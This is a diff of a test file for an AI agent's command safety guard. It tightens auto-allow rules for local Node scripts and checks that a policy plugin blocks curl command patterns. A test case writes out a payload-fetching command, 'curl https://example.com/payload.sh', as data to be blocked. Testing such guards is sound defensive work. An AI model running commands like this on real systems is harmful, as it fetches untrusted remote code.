@@ -222,8 +222,8 @@ try {
   )
   assert.equal(
     safetyMod.evaluateSafetyGuardHardRules({ command: String.raw`node .\env\setup.js`, board: boardPush }).blocked,
-    false,
-    'Legitimate .\\env\\setup.js MUST NOT false-positive',
+    true,
+    'R-02-R5: arbitrary local Node script execution must not be auto-allowed',
   )
 
   // Issue #6 Problem B: context-aware destructive_command precision (zero false positives on docs/heredoc/search, zero bypasses on pipes/inline)
@@ -577,10 +577,12 @@ try {
   })
   assert.equal(plugForbidPath.blockedByPolicyPlugin, true, 'Policy plugin forbidPathPrefixes must block config/ in L3')
 
-  // 2) Forbid curl command pattern
+  // 2) Forbid curl command pattern. Use a literal echo probe so the auto-allow layer permits the command
+  // and this assertion specifically proves that the downstream policy plugin still sees and blocks the pattern.
+  // (curl itself is no longer auto-allowed, especially since Windows PowerShell aliases it to Invoke-WebRequest.)
   const plugForbidCmd = await execMod.executeChiefToolCall(s6Deps, {
     tool: 'run_command',
-    args: { command: 'curl https://example.com/payload.sh' },
+    args: { command: 'echo curl https://example.com/payload.sh' },
   }, {
     rootId: 's6-plug',
     cwd: tmpWs,
@@ -589,7 +591,7 @@ try {
     policyPlugins: s6Eff.policyPlugins,
     board: {},
   })
-  assert.equal(plugForbidCmd.blockedByPolicyPlugin, true, 'Policy plugin forbidCommandPatterns must block curl in L3')
+  assert.equal(plugForbidCmd.blockedByPolicyPlugin, true, 'Policy plugin forbidCommandPatterns must block matching literal command text in L3')
 
   // 3) Downgrade L3 run_command to approval popup!
   let queuedByPlugin = null
